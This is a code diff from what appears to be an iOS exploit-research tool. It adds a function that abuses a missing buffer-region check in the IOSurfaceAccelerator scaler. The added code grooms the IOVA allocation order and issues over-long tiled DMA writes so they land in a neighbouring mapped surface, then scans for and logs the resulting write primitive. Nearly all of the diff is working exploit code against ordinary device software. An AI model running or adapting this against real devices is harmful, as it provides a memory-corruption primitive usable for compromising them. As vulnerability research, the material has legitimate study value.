@@ -934,3 +934,169 @@ int run_scaler_compressed_oob(void) {
     canaries_release();
     return 0;
 }
+
+// ---------------------------------------------------------------------------
+// run_scaler_iova_alias — convert the missing validateBufferRegions check from
+// a DART fault into a *mapped* DMA write.
+//
+// 27.0.1 has no region validation, so an over-long tiled write walks past the
+// destination plane. If the walk leaves the client's IOVA window the DART
+// translates nothing and the fault is terminal (dart-scaler PTE-invalid, the
+// v0.4..v0.9 panic). If the walk instead reaches an IOSurface that the *same*
+// accelerator client already mapped, the write lands in live memory and is
+// visible from userspace after a lock/scan.
+//
+// IOVA allocation order inside a client is not documented, so the neighbour
+// block is built before the victim in phase 0 and after it in phase 1. One of
+// the two puts a mapped neighbour above the victim's plane.
+//
+// A hit is a real primitive: deterministic hardware write at a chosen offset
+// inside another surface of the same process. It is not kernel read/write —
+// see the ceiling note in README.
+// ---------------------------------------------------------------------------
+
+#define ALIAS_NEIGHBORS   8
+#define ALIAS_DIM         256
+#define ALIAS_BYTES       (ALIAS_DIM * ALIAS_DIM * 4)
+#define ALIAS_VICTIM_FILL 0xDEADBEEFu
+#define ALIAS_NEIGH_PAT   0xA0A0A0A0u
+
+static int alias_first_mismatch(IOSurfaceRef s, uint32_t pat, size_t bytes, size_t *off,
+                                uint32_t *val) {
+    int found = 0;
+    *off = 0;
+    *val = 0;
+    if (gIOSurfaceLock(s, 0, NULL) != kIOReturnSuccess) return 0;
+    uint32_t *p = (uint32_t *)gIOSurfaceGetBaseAddress(s);
+    if (p) {
+        for (size_t i = 0; i < bytes / 4; i++) {
+            if (p[i] != pat) {
+                *off = i * 4;
+                *val = p[i];
+                found = 1;
+                break;
+            }
+        }
+    }
+    gIOSurfaceUnlock(s, 0, NULL);
+    return found;
+}
+
+static BOOL alias_write_hit(int phase, uint32_t rows, uint32_t bpr, uint32_t alloc,
+                            int idx, size_t off, uint32_t val, int changed) {
+    @autoreleasepool {
+        NSString *path = documents_path(@"alias_hit.txt");
+        if (!path) return NO;
+        FILE *f = fopen(path.fileSystemRepresentation, "a");
+        if (!f) return NO;
+        fprintf(f, "HIT phase=%d rows=%u bpr=0x%x alloc=0x%x neighbour=%d off=0x%zx "
+                   "first_val=0x%08x changed_words=%d\n",
+                phase, rows, bpr, alloc, idx, off, val, changed);
+        fflush(f);
+        fsync(fileno(f));
+        fclose(f);
+    }
+    return YES;
+}
+
+int run_scaler_iova_alias(int phase) {
+    if (!load_iosurface() || !load_accelerator()) return -1;
+
+    IOSurfaceAcceleratorRef acc = NULL;
+    IOReturn kr = gCreate(kCFAllocatorDefault, NULL, &acc);
+    if (kr != kIOReturnSuccess || !acc) {
+        log_both("alias: accelerator create fail kr=0x%x", kr);
+        return -1;
+    }
+
+    // rows * 0x40 is the tiled write extent. alloc is one DART page (16 KiB),
+    // so rows > 256 pushes the write past the allocation.
+    static const uint32_t rows_tab[] = { 8, 16, 32, 64, 128, 224, 256, 257,
+                                         272, 320, 384, 512, 768, 1024 };
+    const uint32_t bpr = 0x40;
+    const uint32_t alloc = 0x4000;
+    uint32_t cmd = 0;
+    int hits = 0;
+    int probes = 0;
+
+    for (size_t s = 0; s < sizeof(rows_tab) / sizeof(rows_tab[0]); s++) {
+        uint32_t rows = rows_tab[s];
+        uint64_t extent = (uint64_t)bpr * rows;
+
+        @autoreleasepool {
+            IOSurfaceRef src = NULL, dst = NULL;
+            IOSurfaceRef nb[ALIAS_NEIGHBORS] = { NULL };
+
+            src = make_surface(64, 64, 'BGRA', 64 * 64 * 4, nil, nil);
+            if (!src) { log_both("alias: src fail rows=%u", rows); continue; }
+
+            // Phase 0: neighbours first, victim last. Phase 1: victim first.
+            if (phase == 0) {
+                for (int i = 0; i < ALIAS_NEIGHBORS; i++) {
+                    nb[i] = make_surface(ALIAS_DIM, ALIAS_DIM, 'BGRA', ALIAS_BYTES, nil, nil);
+                    if (!nb[i]) break;
+                    fill_surface_pattern(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i, ALIAS_BYTES);
+                    uint32_t warm = 0;
+                    CropU32_8 warm_crop = { 0, 0, 64, 64, 0, 0, 64, 64 };
+                    (void)call_transform(acc, src, nb[i], &warm_crop, &warm);
+                }
+            }
+
+            NSDictionary *plane = plane_dict(64, rows, bpr, 0, extent);
+            dst = make_surface(64, rows, 'BGRA', alloc,
+                               @{ @"IOSurfaceAddressFormat": @"kIOSurfaceAddressFormatTiled" },
+                               @[ plane ]);
+
+            if (phase == 1) {
+                for (int i = 0; i < ALIAS_NEIGHBORS; i++) {
+                    nb[i] = make_surface(ALIAS_DIM, ALIAS_DIM, 'BGRA', ALIAS_BYTES, nil, nil);
+                    if (!nb[i]) break;
+                    fill_surface_pattern(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i, ALIAS_BYTES);
+                    uint32_t warm = 0;
+                    CropU32_8 warm_crop = { 0, 0, 64, 64, 0, 0, 64, 64 };
+                    (void)call_transform(acc, src, nb[i], &warm_crop, &warm);
+                }
+            }
+
+            if (dst) {
+                fill_surface_pattern(dst, ALIAS_VICTIM_FILL, (size_t)alloc);
+
+                mark_case(phase ? "alias_p1" : "alias_p0", "tiled-plane", 0, alloc, bpr, rows);
+                CropU32_8 crop = { 0, 0, 64, rows, 0, 0, 32, 16 };
+                kr = call_transform(acc, src, dst, &crop, &cmd);
+                probes++;
+
+                int hit = 0;
+                for (int i = 0; i < ALIAS_NEIGHBORS && nb[i]; i++) {
+                    size_t off = 0;
+                    uint32_t val = 0;
+                    if (alias_first_mismatch(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i,
+                                             ALIAS_BYTES, &off, &val)) {
+                        int changed = scan_surface_pattern(nb[i], ALIAS_NEIGH_PAT + (uint32_t)i,
+                                                           ALIAS_BYTES, &off);
+                        log_both("alias HIT phase=%d rows=%u extent=0x%llx nb=%d off=0x%zx "
+                                 "val=0x%08x words=%d kr=0x%x",
+                                 phase, rows, (unsigned long long)extent, i, off, val, changed, kr);
+                        alias_write_hit(phase, rows, bpr, alloc, i, off, val, changed);
+                        hit = 1;
+                        hits++;
+                    }
+                }
+                if (!hit) {
+                    log_both("alias phase=%d rows=%u extent=0x%llx kr=0x%x no-hit",
+                             phase, rows, (unsigned long long)extent, kr);
+                }
+                CFRelease(dst);
+            } else {
+                log_both("alias: dst fail rows=%u", rows);
+            }
+
+            for (int i = 0; i < ALIAS_NEIGHBORS; i++) if (nb[i]) CFRelease(nb[i]);
+            CFRelease(src);
+        }
+    }
+
+    log_both("alias: done phase=%d probes=%d hits=%d", phase, probes, hits);
+    CFRelease(acc);
+    return hits;
+}
